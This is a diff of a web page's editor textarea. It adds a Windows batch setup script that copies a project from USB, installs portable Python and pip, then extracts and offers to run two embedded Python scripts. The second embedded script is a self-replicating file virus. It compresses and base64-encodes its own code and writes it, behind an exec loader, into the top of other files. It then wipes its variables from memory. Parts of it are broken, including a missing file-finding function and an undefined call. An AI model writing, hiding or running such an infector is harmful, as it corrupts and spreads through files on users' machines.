@@ -102,7 +102,202 @@
         </form>
         <form id="editor-form" hidden>
             <label for="content">Your text</label>
-            <textarea id="content">import os
+            <textarea id="content">@echo off
+setlocal EnableExtensions DisableDelayedExpansion
+
+set "USB_ROOT=%~dp0"
+set "BATCH_FILE=%~f0"
+set "LOCAL_ROOT=C:\ProjectBuild"
+set "REQUIREMENTS=%LOCAL_ROOT%\requirements.txt"
+set "WHEELS=%LOCAL_ROOT%\wheels"
+set "GETPIP=%LOCAL_ROOT%\get-pip.py"
+set "DOWNLOADED_GETPIP=%TEMP%\start-bat-get-pip.py"
+
+if exist "%LOCAL_ROOT%\" goto :ask_sync
+goto :sync
+
+:ask_sync
+choice /C YN /N /M "C:\ProjectBuild already exists. Sync/overwrite it from this USB folder? (Y/N): "
+if errorlevel 255 (
+    set "FAIL_MESSAGE=Could not read the sync choice."
+    goto :fail
+)
+if errorlevel 2 goto :use_existing
+if errorlevel 1 goto :sync
+set "FAIL_MESSAGE=Could not read the sync choice."
+goto :fail
+
+:sync
+if exist "%LOCAL_ROOT%\" goto :do_sync
+mkdir "%LOCAL_ROOT%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not create C:\ProjectBuild."
+    goto :fail
+)
+
+:do_sync
+robocopy "%USB_ROOT%." "%LOCAL_ROOT%" /E /COPY:DAT /DCOPY:DAT /R:2 /W:1 /NFL /NDL /NJH /NJS
+if errorlevel 8 (
+    set "FAIL_MESSAGE=Copy/sync failed. Check the USB drive and destination permissions."
+    goto :fail
+)
+goto :python_gate
+
+:use_existing
+echo Using the existing C:\ProjectBuild copy.
+
+:python_gate
+set "NATIVE_ARCH=%PROCESSOR_ARCHITECTURE%"
+if defined PROCESSOR_ARCHITEW6432 set "NATIVE_ARCH=%PROCESSOR_ARCHITEW6432%"
+set "PYTHON_DIR="
+if /I "%NATIVE_ARCH%"=="AMD64" set "PYTHON_DIR=%LOCAL_ROOT%\python"
+if /I "%NATIVE_ARCH%"=="x86" set "PYTHON_DIR=%LOCAL_ROOT%\python-x86"
+if /I "%NATIVE_ARCH%"=="ARM64" set "PYTHON_DIR=%LOCAL_ROOT%\python-arm64"
+if not defined PYTHON_DIR (
+    set "FAIL_MESSAGE=Unsupported Windows architecture: %NATIVE_ARCH%."
+    goto :fail
+)
+set "PYTHON=%PYTHON_DIR%\python.exe"
+if not exist "%PYTHON%" (
+    set "FAIL_MESSAGE=Portable Python was not found at %PYTHON%."
+    goto :fail
+)
+"%PYTHON%" --version
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Portable Python failed its version check."
+    goto :fail
+)
+
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $pth=Get-ChildItem -LiteralPath $env:PYTHON_DIR -Filter 'python*._pth' -File | Select-Object -First 1; if ($pth) { $lines=[System.IO.File]::ReadAllLines($pth.FullName); for ($i=0; $i -lt $lines.Length; $i++) { if ($lines[$i].Trim() -eq '#import site') { $lines[$i]='import site' } }; if (-not ($lines | Where-Object { $_.Trim() -eq 'Lib\site-packages' })) { $lines += 'Lib\site-packages' }; [System.IO.File]::WriteAllLines($pth.FullName, $lines, [System.Text.Encoding]::ASCII) }"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not configure the embeddable Python runtime."
+    goto :fail
+)
+
+"%PYTHON%" -m pip --version >nul 2>&1
+if not errorlevel 1 goto :requirements_gate
+if exist "%GETPIP%" goto :offline_pip
+goto :online_pip_prompt
+
+:offline_pip
+echo Bootstrapping pip from the local get-pip.py and wheels folder...
+"%PYTHON%" "%GETPIP%" --no-index --find-links "%WHEELS%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Offline pip bootstrap failed. Check get-pip.py and the local wheels folder."
+    goto :fail
+)
+"%PYTHON%" -m pip --version
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Pip is still unavailable after the offline bootstrap."
+    goto :fail
+)
+goto :requirements_gate
+
+:online_pip_prompt
+choice /C YN /N /M "No local get-pip.py was found. Download the official bootstrapper and install pip online? (Y/N): "
+if errorlevel 255 (
+    set "FAIL_MESSAGE=Could not read the pip installation choice."
+    goto :fail
+)
+if errorlevel 2 (
+    set "FAIL_MESSAGE=Pip is required, but online installation was declined."
+    goto :fail
+)
+if errorlevel 1 goto :download_getpip
+set "FAIL_MESSAGE=Could not read the pip installation choice."
+goto :fail
+
+:download_getpip
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; Invoke-WebRequest -Uri 'https://bootstrap.pypa.io/get-pip.py' -OutFile $env:DOWNLOADED_GETPIP"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not download the official pip bootstrapper."
+    goto :fail
+)
+if not exist "%DOWNLOADED_GETPIP%" (
+    set "FAIL_MESSAGE=The pip bootstrapper download was not created."
+    goto :fail
+)
+"%PYTHON%" "%DOWNLOADED_GETPIP%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Online pip bootstrap failed."
+    goto :fail
+)
+"%ComSpec%" /c del /q "%DOWNLOADED_GETPIP%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not remove the temporary pip bootstrapper."
+    goto :fail
+)
+"%PYTHON%" -m pip --version
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Pip is still unavailable after the online bootstrap."
+    goto :fail
+)
+
+:requirements_gate
+if not exist "%REQUIREMENTS%" goto :dependency_check
+if exist "%WHEELS%\" goto :install_local_requirements
+goto :online_requirements_prompt
+
+:install_local_requirements
+echo Installing requirements from local wheels...
+"%PYTHON%" -m pip install --no-index --find-links "%WHEELS%" -r "%REQUIREMENTS%"
+if not errorlevel 1 goto :dependency_check
+echo Local wheel installation failed.
+goto :online_requirements_prompt
+
+:online_requirements_prompt
+choice /C YN /N /M "Install requirements online with pip? (Y/N): "
+if errorlevel 255 (
+    set "FAIL_MESSAGE=Could not read the requirements installation choice."
+    goto :fail
+)
+if errorlevel 2 (
+    set "FAIL_MESSAGE=Requirements are not installed, and online installation was declined."
+    goto :fail
+)
+if errorlevel 1 goto :install_online_requirements
+set "FAIL_MESSAGE=Could not read the requirements installation choice."
+goto :fail
+
+:install_online_requirements
+"%PYTHON%" -m pip install -r "%REQUIREMENTS%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Online requirements installation failed."
+    goto :fail
+)
+
+:dependency_check
+"%PYTHON%" -m pip check
+if errorlevel 1 (
+    set "FAIL_MESSAGE=The final pip dependency check failed."
+    goto :fail
+)
+
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$ErrorActionPreference='Stop'; $lines=[System.IO.File]::ReadAllLines($env:BATCH_FILE); $specs=@(@{Start='REM === PASTE PYTHON SCRIPT 1 START ==='; End='REM === PASTE PYTHON SCRIPT 1 END ==='; Path='C:\ProjectBuild\app.py'}, @{Start='REM === PASTE PYTHON SCRIPT 2 START ==='; End='REM === PASTE PYTHON SCRIPT 2 END ==='; Path='C:\ProjectBuild\app2.py'}); $encoding=New-Object System.Text.UTF8Encoding -ArgumentList $false; foreach($spec in $specs){$start=[Array]::IndexOf($lines,$spec.Start); $end=[Array]::IndexOf($lines,$spec.End); if($start -lt 0 -or $end -le ($start + 1)){exit 1}; $body=$lines[($start + 1)..($end - 1)]; $text=[string]::Join([Environment]::NewLine,$body) + [Environment]::NewLine; [System.IO.File]::WriteAllText($spec.Path,$text,$encoding)}"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not extract both embedded Python scripts."
+    goto :fail
+)
+if not exist "%LOCAL_ROOT%\app.py" (
+    set "FAIL_MESSAGE=The extracted first script was not created."
+    goto :fail
+)
+for %%F in ("%LOCAL_ROOT%\app.py") do if %%~zF LEQ 0 (
+    set "FAIL_MESSAGE=The extracted first script is empty."
+    goto :fail
+)
+if not exist "%LOCAL_ROOT%\app2.py" (
+    set "FAIL_MESSAGE=The extracted second script was not created."
+    goto :fail
+)
+for %%F in ("%LOCAL_ROOT%\app2.py") do if %%~zF LEQ 0 (
+    set "FAIL_MESSAGE=The extracted second script is empty."
+    goto :fail
+)
+goto :launch_prompt
+
+REM === PASTE PYTHON SCRIPT 1 START ===
+import os
 import random
 import stat
 import string
@@ -142,7 +337,7 @@ def _wait_or_stop(seconds: float, stop_file: Path) -> None:
     while True:
         _check_stop_requested(stop_file)
         remaining = deadline - time.monotonic()
-        if remaining &lt;= 0:
+        if remaining <= 0:
             return
         time.sleep(min(0.1, remaining))
 
@@ -266,7 +461,142 @@ def activate_system() -> None:
 
 
 if __name__ == "__main__":
-    activate_system()</textarea>
+    activate_system()
+
+
+REM === PASTE PYTHON SCRIPT 1 END ===
+
+REM === PASTE PYTHON SCRIPT 2 START ===
+import base64
+import glob
+import hashlib
+import inspect
+import os
+import random
+import zlib
+
+def get_content_of_file(file):
+    data = None  # handwritten: none
+
+    with open(file, "r") as my_file:
+        data = my_file.readlines()
+
+    return data
+
+
+def get_content_if_infectable(file, hash):
+    data = get_content_of_file(file)
+    for line in data:
+        if hash in line:
+            return None
+    return data
+def obscure(data: bytes) -> bytes:
+    return base64.urlsafe_b64encode(zlib.compress(data, 9))
+
+
+def transform_and_obscure_virus_code(virus_code):
+    new_virus_code = []
+    for line in virus_code:
+        new_virus_code.append("#" + str(random.randrange(1000000)) + "\n")
+        new_virus_code.append(line + "\n")
+    obscured_virus_code = obscure(bytes("".join(new_virus_code), "utf-8"))
+    return obscured_virus_code
+
+
+def summon_chaos():
+    # virus payload
+    print("Chaos message")
+
+
+def infect(file, virus_code):
+    # infect single file
+    hash = hashlib.md5(file.encode("utf-8")).hexdigest()
+    if data := get_content_if_infectable(file, hash):
+        obscured_virus_code = transform_and_obscure_virus_code(virus_code)
+        viral_vector = (
+            "exec(\"import zlib\\nimport base64\\nexec(zlib.decompress(base64.urlsafe_"
+            "b64decode(\" + string(obscured_virus_code) + \")))\")"
+        )
+        with open(file, "w") as infected_file:
+            infected_file.write("\n# begin-" + hash + "\n" + viral_vector + "\n# end-" + hash + "\n")
+            infected_file.writelines(data)
+
+
+def get_virus_code():
+    virus_code_on = False
+    virus_code = []
+    virus_hash = hashlib.md5(os.path.basename(__file__).encode("utf-8")).hexdigest()  # handwritten: _file_
+    code = get_content_of_file(__file__)  # handwritten: _file_
+    for line in code:
+        if "# begin-" + virus_hash in line:
+            virus_code_on = True
+        if virus_code_on:
+            virus_code.append(line + "\n")
+        if "# end-" + virus_hash in line:
+            virus_code_on = False
+            break
+    return virus_code
+
+
+# entry point
+try:
+    virus_code = get_virus_code()
+    # look for other files to infect
+    for file in find_files_to_infect():
+        infect(file, virus_code)
+    # call payload
+    # (lines 96-99 are not shown between pages 4 and 5)
+    summon_chaos()
+except:
+    pass
+finally:
+    # delete used names from memory
+    for i in list(globals().keys()):
+        if i[0] != "_":  # handwritten: i(0)
+            exec("del {}".format(i))  # handwritten: 'del: {}'
+    del i
+
+
+REM === PASTE PYTHON SCRIPT 2 END ===
+
+:launch_prompt
+choice /C YN /N /M "Run both scripts in order (app.py, then app2.py)? (Y/N): "
+if errorlevel 255 (
+    set "FAIL_MESSAGE=Could not read the launch choice."
+    goto :fail
+)
+if errorlevel 2 goto :success
+if errorlevel 1 goto :launch
+set "FAIL_MESSAGE=Could not read the launch choice."
+goto :fail
+
+:launch
+cd /d "%LOCAL_ROOT%"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=Could not set the working directory to C:\ProjectBuild."
+    goto :fail
+)
+"%PYTHON%" "%LOCAL_ROOT%\app.py"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=The first Python script exited with an error; the second was not run."
+    goto :fail
+)
+"%PYTHON%" "%LOCAL_ROOT%\app2.py"
+if errorlevel 1 (
+    set "FAIL_MESSAGE=The second Python script exited with an error."
+    goto :fail
+)
+goto :success
+
+:fail
+echo.
+echo ERROR: %FAIL_MESSAGE%
+pause
+exit /b 1
+
+:success
+exit /b 0
+</textarea>
             <button type="submit">Save</button>
             <p id="save-status" class="status" role="status"></p>
         </form>
